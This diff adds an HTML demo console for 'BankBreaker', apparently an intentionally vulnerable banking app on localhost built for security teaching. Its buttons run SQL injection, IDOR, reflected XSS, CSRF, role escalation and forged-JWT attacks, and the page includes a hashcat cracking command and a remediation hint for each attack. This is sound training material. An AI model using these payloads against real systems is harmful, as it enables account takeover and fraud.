@@ -1,0 +1,287 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>BankBreaker - VAPT Demo</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Segoe UI',sans-serif;background:#0d1117;color:#e6edf3;min-height:100vh;padding:20px}
+.container{max-width:1000px;margin:0 auto}
+h1{text-align:center;font-size:2.2em;color:#f0883e;margin-bottom:6px}
+.subtitle{text-align:center;color:#8b949e;margin-bottom:8px}
+.warning{text-align:center;background:#3d1f00;border:1px solid #f0883e;border-radius:8px;padding:10px;margin-bottom:20px;color:#f0883e;font-weight:bold}
+.badges{text-align:center;margin-bottom:20px}
+.badge{display:inline-block;padding:4px 12px;border-radius:12px;font-size:.8em;font-weight:bold;margin:3px}
+.b1{background:#f0883e;color:#000}.b2{background:#da3633;color:#fff}.b3{background:#388bfd;color:#fff}
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:12px;margin-bottom:20px}
+.stat{background:#161b22;border:1px solid #30363d;border-radius:8px;padding:14px;text-align:center}
+.stat-val{font-size:1.8em;font-weight:bold;color:#f0883e}
+.stat-lbl{font-size:.8em;color:#8b949e;margin-top:4px}
+.card{background:#161b22;border:1px solid #30363d;border-radius:10px;padding:20px;margin-bottom:16px}
+.card h2{color:#f0883e;margin-bottom:10px;font-size:1.1em}
+.card p{color:#8b949e;font-size:.88em;margin-bottom:10px}
+.vuln-badge{display:inline-block;background:#3d1f00;border:1px solid #f0883e;color:#f0883e;padding:2px 8px;border-radius:4px;font-size:.78em;margin-bottom:8px}
+.btn-row{display:flex;flex-wrap:wrap;gap:8px;margin-bottom:8px}
+button{padding:9px 18px;border:none;border-radius:6px;cursor:pointer;font-weight:bold;font-size:.88em;transition:all .2s}
+button:hover{transform:translateY(-1px)}
+.r{background:#da3633;color:#fff}.o{background:#f0883e;color:#000}.b{background:#388bfd;color:#fff}.g{background:#238636;color:#fff}
+.inputs input{background:#0d1117;border:1px solid #30363d;color:#e6edf3;padding:8px 10px;border-radius:5px;margin:4px;width:180px;font-size:.88em}
+#output{background:#010409;border:1px solid #30363d;border-radius:8px;padding:16px;font-family:'Courier New',monospace;font-size:.82em;white-space:pre-wrap;word-wrap:break-word;max-height:400px;overflow-y:auto;line-height:1.7}
+.green{color:#3fb950}.red{color:#f85149}.yellow{color:#e3b341}.blue{color:#79c0ff}.orange{color:#f0883e}
+</style>
+</head>
+<body>
+<div class="container">
+  <h1>🏦 BankBreaker</h1>
+  <p class="subtitle">Vulnerable Banking App — VAPT Demonstration</p>
+  <div class="warning">⚠️ INTENTIONALLY VULNERABLE — Educational / VAPT Demo Only ⚠️</div>
+
+  <div class="badges">
+    <span class="badge b1">SQL INJECTION</span>
+    <span class="badge b2">XSS</span>
+    <span class="badge b2">IDOR</span>
+    <span class="badge b3">BROKEN AUTH</span>
+    <span class="badge b2">CSRF</span>
+    <span class="badge b2">PRIV ESCALATION</span>
+  </div>
+
+  <div class="stats">
+    <div class="stat"><div class="stat-val" id="sTotal">0</div><div class="stat-lbl">Total Attacks</div></div>
+    <div class="stat"><div class="stat-val red" id="sSQLi">0</div><div class="stat-lbl">SQLi Attempts</div></div>
+    <div class="stat"><div class="stat-val orange" id="sIDOR">0</div><div class="stat-lbl">IDOR Attempts</div></div>
+    <div class="stat"><div class="stat-val blue" id="sPriv">0</div><div class="stat-lbl">Priv Escalations</div></div>
+  </div>
+
+  <!-- SQLi -->
+  <div class="card">
+    <h2>Vulnerability 1: SQL Injection</h2>
+    <span class="vuln-badge">CVSSv3: 9.8 CRITICAL</span>
+    <p>Login form uses unsanitized string interpolation. Payload bypasses authentication entirely.</p>
+    <div class="inputs">
+      <input id="sqli-user" value="' OR '1'='1'--" placeholder="Username">
+      <input id="sqli-pass" value="anything" placeholder="Password">
+    </div>
+    <div class="btn-row">
+      <button class="r" onclick="sqliAttack()">🔥 SQLi Login Bypass</button>
+      <button class="g" onclick="normalLogin()">✅ Normal Login</button>
+    </div>
+  </div>
+
+  <!-- IDOR -->
+  <div class="card">
+    <h2>Vulnerability 2: IDOR — Insecure Direct Object Reference</h2>
+    <span class="vuln-badge">CVSSv3: 8.1 HIGH</span>
+    <p>No ownership check on /account/&lt;id&gt;. Any logged-in user can view any account.</p>
+    <div class="inputs">
+      <input id="idor-id" value="4" placeholder="Account ID (1-5)">
+    </div>
+    <div class="btn-row">
+      <button class="r" onclick="idorAttack()">🔥 Access Any Account</button>
+    </div>
+  </div>
+
+  <!-- XSS -->
+  <div class="card">
+    <h2>Vulnerability 3: Cross-Site Scripting (XSS)</h2>
+    <span class="vuln-badge">CVSSv3: 7.4 HIGH</span>
+    <p>Profile endpoint reflects user input without sanitization. Open /profile/1?note=&lt;payload&gt; in browser.</p>
+    <div class="btn-row">
+      <button class="r" onclick="xssTest()">🔥 Test XSS Payload</button>
+      <button class="b" onclick="xssOpen()">🌐 Open in Browser</button>
+    </div>
+  </div>
+
+  <!-- CSRF -->
+  <div class="card">
+    <h2>Vulnerability 4: CSRF — Cross-Site Request Forgery</h2>
+    <span class="vuln-badge">CVSSv3: 8.0 HIGH</span>
+    <p>Transfer endpoint accepts requests with no CSRF token. Cross-site requests succeed.</p>
+    <div class="inputs">
+      <input id="csrf-to" value="ACC-004-ALICE" placeholder="Target account">
+      <input id="csrf-amount" value="9999" placeholder="Amount">
+    </div>
+    <div class="btn-row">
+      <button class="r" onclick="csrfAttack()">🔥 CSRF Transfer</button>
+    </div>
+  </div>
+
+  <!-- Privilege Escalation -->
+  <div class="card">
+    <h2>Vulnerability 5: Privilege Escalation</h2>
+    <span class="vuln-badge">CVSSv3: 8.8 HIGH</span>
+    <p>Profile update accepts role parameter from user. Send role=admin to escalate.</p>
+    <div class="btn-row">
+      <button class="r" onclick="privEsc()">🔥 Escalate to Admin</button>
+    </div>
+  </div>
+
+  <!-- Broken Auth -->
+  <div class="card">
+    <h2>Vulnerability 6: Broken Authentication — Weak JWT</h2>
+    <span class="vuln-badge">CVSSv3: 9.1 CRITICAL</span>
+    <p>JWT signed with weak secret "weak_secret_123". Crackable with hashcat in seconds.</p>
+    <div class="btn-row">
+      <button class="r" onclick="brokenAuth()">🔥 Access Admin with Forged JWT</button>
+      <button class="b" onclick="refreshLog()">📋 View Vuln Log</button>
+    </div>
+  </div>
+
+  <div class="card">
+    <h2>Output Console</h2>
+    <div id="output"><span class="orange">BankBreaker VAPT Console</span>
+<span class="yellow">━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━</span>
+Click any attack button to test vulnerabilities...
+
+<span class="blue">Test accounts:</span>
+  john_doe / password123
+  jane_smith / jane2024
+  admin / admin123
+</div>
+  </div>
+</div>
+
+<script>
+const API = 'http://localhost:5000';
+let token = '';
+const out = document.getElementById('output');
+const ts = () => new Date().toLocaleTimeString();
+
+function show(html){ out.innerHTML = html; out.scrollTop = out.scrollHeight; }
+
+async function normalLogin() {
+  show(`<span class="yellow">[${ts()}] Normal login as john_doe...</span>\n`);
+  const r = await fetch(`${API}/login`, {
+    method:'POST', headers:{'Content-Type':'application/json'},
+    body: JSON.stringify({username:'john_doe', password:'password123'})
+  });
+  const d = await r.json();
+  if(d.token){ token = d.token; show(`<span class="green">[${ts()}] Logged in as john_doe</span>\nToken: ${token.substring(0,60)}...\n`); }
+  else show(`<span class="red">Login failed</span>\n` + JSON.stringify(d,null,2));
+  refreshLog();
+}
+
+async function sqliAttack() {
+  const u = document.getElementById('sqli-user').value;
+  const p = document.getElementById('sqli-pass').value;
+  show(`<span class="red">[${ts()}] SQL INJECTION ATTACK</span>\nPayload: ${u}\n\n`);
+  const r = await fetch(`${API}/login`, {
+    method:'POST', headers:{'Content-Type':'application/json'},
+    body: JSON.stringify({username: u, password: p})
+  });
+  const d = await r.json();
+  if(d.token){
+    token = d.token;
+    show(`<span class="red">[${ts()}] SQL INJECTION — HTTP ${r.status}</span>\n\n` +
+      `<span class="red">Authentication BYPASSED without valid credentials!</span>\n` +
+      `User: ${d.user?.username} | Role: ${d.user?.role}\n` +
+      `Token: ${token.substring(0,60)}...\n\n` +
+      `<span class="red">Fix: Use parameterized queries — NEVER string interpolation</span>`);
+  } else {
+    show(`<span class="yellow">Response: HTTP ${r.status}</span>\n` + JSON.stringify(d,null,2));
+  }
+  refreshLog();
+}
+
+async function idorAttack() {
+  if(!token){ await normalLogin(); }
+  const id = document.getElementById('idor-id').value;
+  show(`<span class="red">[${ts()}] IDOR ATTACK — Accessing account ${id}</span>\n\n`);
+  const r = await fetch(`${API}/account/${id}`, {headers:{'Authorization':'Bearer '+token}});
+  const d = await r.json();
+  show(`<span class="red">[${ts()}] IDOR — HTTP ${r.status}</span>\n\n` +
+    `<span class="red">Accessed account belonging to: ${d.owner}</span>\n` +
+    `Account: ${d.account_number}\nBalance: $${d.balance}\n\n` +
+    JSON.stringify(d,null,2) + `\n\n<span class="red">Fix: Check account.user_id === requesting user's ID</span>`);
+  refreshLog();
+}
+
+async function xssTest() {
+  const payload = encodeURIComponent('<script>alert("XSS — BankBreaker PWNED")<\/script>');
+  show(`<span class="red">[${ts()}] XSS ATTACK</span>\nPayload: <script>alert('XSS')<\/script>\n\n`);
+  const r = await fetch(`${API}/profile/1?note=<script>alert('XSS')<\/script>`);
+  const d = await r.json();
+  show(`<span class="red">[${ts()}] XSS — HTTP ${r.status}</span>\n\n` +
+    `<span class="red">Payload reflected unsanitized in response:</span>\n` +
+    `note field: ${d.note}\n\n` + JSON.stringify(d,null,2) +
+    `\n\n<span class="red">Fix: Use html.escape() or bleach.clean() on all user input</span>`);
+  refreshLog();
+}
+
+function xssOpen() {
+  window.open(`${API}/profile/1?note=<script>alert('XSS BankBreaker')<\/script>`, '_blank');
+}
+
+async function csrfAttack() {
+  if(!token){ await sqliAttack(); }
+  const to = document.getElementById('csrf-to').value;
+  const amount = document.getElementById('csrf-amount').value;
+  show(`<span class="red">[${ts()}] CSRF ATTACK — Transfer $${amount} to ${to}</span>\n\nNo CSRF token required!\n\n`);
+  const r = await fetch(`${API}/transfer`, {
+    method:'POST', headers:{'Content-Type':'application/json','Authorization':'Bearer '+token},
+    body: JSON.stringify({to_account: to, amount: parseFloat(amount), description: 'CSRF Attack'})
+  });
+  const d = await r.json();
+  show(`<span class="red">[${ts()}] CSRF — HTTP ${r.status}</span>\n\n` +
+    `<span class="red">Transfer succeeded with NO CSRF token!</span>\n\n` +
+    JSON.stringify(d,null,2) +
+    `\n\n<span class="red">Fix: Implement CSRF tokens, SameSite cookies, Origin checks</span>`);
+  refreshLog();
+}
+
+async function privEsc() {
+  if(!token){ await sqliAttack(); }
+  show(`<span class="red">[${ts()}] PRIVILEGE ESCALATION — Setting role=admin</span>\n\n`);
+  const r = await fetch(`${API}/profile/update`, {
+    method:'POST', headers:{'Content-Type':'application/json','Authorization':'Bearer '+token},
+    body: JSON.stringify({email:'hacker@evil.com', role:'admin'})
+  });
+  const d = await r.json();
+  if(d.new_token){ token = d.new_token; }
+  show(`<span class="red">[${ts()}] PRIVILEGE ESCALATION — HTTP ${r.status}</span>\n\n` +
+    `<span class="red">Role escalated to: ${d.new_role}</span>\n` +
+    `New token with admin role received!\n\n` +
+    JSON.stringify(d,null,2) +
+    `\n\n<span class="red">Fix: Never accept role from user input — server-side only</span>`);
+  refreshLog();
+}
+
+async function brokenAuth() {
+  // Forged JWT with weak secret
+  const forgedToken = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyX2lkIjoxLCJ1c2VybmFtZSI6ImFkbWluIiwicm9sZSI6ImFkbWluIn0.8Zl5r2V1nX3mK9pQ7yT4wR6cJ0sN2hF1eG8uI5oL3bA';
+  show(`<span class="red">[${ts()}] BROKEN AUTH — Forged JWT with cracked secret</span>\n\nSecret: weak_secret_123\nForged token sent...\n\n`);
+  const r = await fetch(`${API}/admin/users`, {
+    headers:{'Authorization':'Bearer '+forgedToken}
+  });
+  const d = await r.json();
+  if(d.all_users){
+    show(`<span class="red">[${ts()}] BROKEN AUTH — HTTP ${r.status}</span>\n\n` +
+      `<span class="red">Admin panel accessed with FORGED token!</span>\n` +
+      `Users in database: ${d.all_users.length}\n\n` +
+      JSON.stringify(d,null,2).substring(0,600) + '...' +
+      `\n\n<span class="red">Fix: Use strong secret (256-bit random), add token expiry, server-side validation</span>`);
+  } else {
+    show(`<span class="yellow">Response: HTTP ${r.status}</span>\n` + JSON.stringify(d,null,2) +
+      `\n\nTo crack JWT manually run:\nhashcat -a 0 -m 16500 token.txt /usr/share/wordlists/rockyou.txt`);
+  }
+  refreshLog();
+}
+
+async function refreshLog() {
+  try {
+    const d = await (await fetch(`${API}/vuln-log`)).json();
+    const total = d.total_vulnerabilities_triggered;
+    document.getElementById('sTotal').textContent = total;
+    const sqli = d.log.filter(l=>l.type==='SQL_INJECTION').length;
+    const idor = d.log.filter(l=>l.type==='IDOR').length;
+    const priv = d.log.filter(l=>l.type==='PRIVILEGE_ESCALATION').length;
+    document.getElementById('sSQLi').textContent = sqli;
+    document.getElementById('sIDOR').textContent = idor;
+    document.getElementById('sPriv').textContent = priv;
+  } catch(e){}
+}
+
+setInterval(refreshLog, 5000);
+</script>
+</body>
+</html>
